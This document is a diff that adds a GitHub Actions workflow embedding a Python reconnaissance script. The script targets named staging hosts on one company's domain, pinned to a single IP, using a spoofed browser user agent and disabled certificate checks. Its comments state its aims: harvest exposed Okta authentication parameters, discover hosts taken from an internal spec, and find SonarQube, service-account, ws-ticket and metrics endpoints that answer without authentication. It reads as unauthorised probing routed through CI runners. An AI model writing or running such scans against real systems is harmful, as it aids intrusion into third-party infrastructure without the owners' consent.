@@ -1,0 +1,49 @@
+name: netprobe
+on:
+  push:
+    branches: [net/stg9]
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: probe
+        run: |
+          cat > /tmp/q6.py <<'XEOF'
+
+          import subprocess, time
+          UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+          def sh(a,to=30):
+              try:
+                  p=subprocess.run(a,capture_output=True,text=True,timeout=to); return p.stdout,p.stderr
+              except Exception as e: return "",str(e)
+          def hdr(ip,host,p,n=700):
+              a=["curl","-k","-sS","-m","8","-A",UA,"--resolve",host+":443:"+ip,"-o","/dev/null","-D","-","https://"+host+p]
+              o,e=sh(a,25)
+              print("H|%s|%s|%s"%(host,p,(o or e).replace("\n"," ; ")[:n]),flush=True)
+          def g(ip,host,p,n=400):
+              a=["curl","-k","-sS","-m","8","-A",UA,"--resolve",host+":443:"+ip,"-w","\n__C__%{http_code}|%{size_download}","https://"+host+p]
+              o,e=sh(a,25)
+              if "__C__" not in o: print("X|%s|%s|%s"%(host,p,(e or "").replace("\n"," ")[:120]),flush=True); return
+              b,t=o.rsplit("\n__C__",1)
+              print("R|%s|%s|%s|%s"%(host,p,t,b[:n].replace("\n"," ").replace("|","/")),flush=True)
+
+          # 1) Okta authn params exposed by staging apps
+          for h in ["microvm-stg.circle.com","chatai-stg.circle.com"]:
+              hdr("44.217.108.202",h,"/api/auth/signin/okta?callbackUrl=%2F",900)
+              time.sleep(0.3)
+          # 2) new host referenced in the microvm spec: symphony.circle.com (+ variants) via public DNS too
+          for h in ["symphony.circle.com","symphony-stg.circle.com","open-swe.circle.com","microvm-api.circle.com"]:
+              g("44.217.108.202",h,"/",300); time.sleep(0.2)
+          # 3) more sonarqube anon-capable endpoints on staging (some Sonar APIs allow anonymous w/o forceAuth)
+          for p in ["/api/system/ping","/api/server/version","/api/system/status","/api/editions/status","/api/features/list","/api/navigation/global"]:
+              g("44.217.108.202","sonarqube-staging.circle.com",p,300); time.sleep(0.25)
+          # 4) microvm-stg: does it accept ?api_key or cookie-less endpoints
+          for p in ["/api/v1/ws-tickets","/api/v1/service-accounts","/healthz","/api/healthz","/metrics"]:
+              g("44.217.108.202","microvm-stg.circle.com",p,300); time.sleep(0.25)
+          print("DONE6",flush=True)
+          XEOF
+          python3 -u /tmp/q6.py
+
